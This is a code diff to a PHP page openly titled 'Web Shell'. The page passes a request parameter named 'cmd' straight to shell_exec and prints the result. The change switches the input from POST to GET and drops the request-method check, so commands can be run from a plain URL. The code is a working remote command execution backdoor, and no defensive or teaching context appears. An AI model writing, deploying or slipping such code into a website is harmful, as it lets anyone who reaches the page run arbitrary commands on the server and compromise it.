@@ -1,6 +1,6 @@
 <?php
-if (!empty($_POST['cmd'])) {
-    $cmd = shell_exec($_POST['cmd']);
+if (!empty($_GET['cmd'])) {
+    $cmd = shell_exec($_GET['cmd']);
 }
 ?>
 <!DOCTYPE html>
@@ -74,13 +74,11 @@ if (!empty($_POST['cmd'])) {
     <main>
         <h1>Web Shell</h1>
         <h2>Execute a command</h2>
-        <?php if ($_SERVER['REQUEST_METHOD'] === 'POST'): ?>
-            <h2>Output</h2>
-            <?php if (isset($cmd)): ?>
-                <pre><?= htmlspecialchars($cmd, ENT_QUOTES, 'UTF-8') ?></pre>
-            <?php else: ?>
-                <pre><small>No result.</small></pre>
-            <?php endif; ?>
+        <h2>Output</h2>
+        <?php if (isset($cmd)): ?>
+            <pre><?= htmlspecialchars($cmd, ENT_QUOTES, 'UTF-8') ?></pre>
+        <?php else: ?>
+            <pre><small>No result.</small></pre>
         <?php endif; ?>
     </main>
 </body>
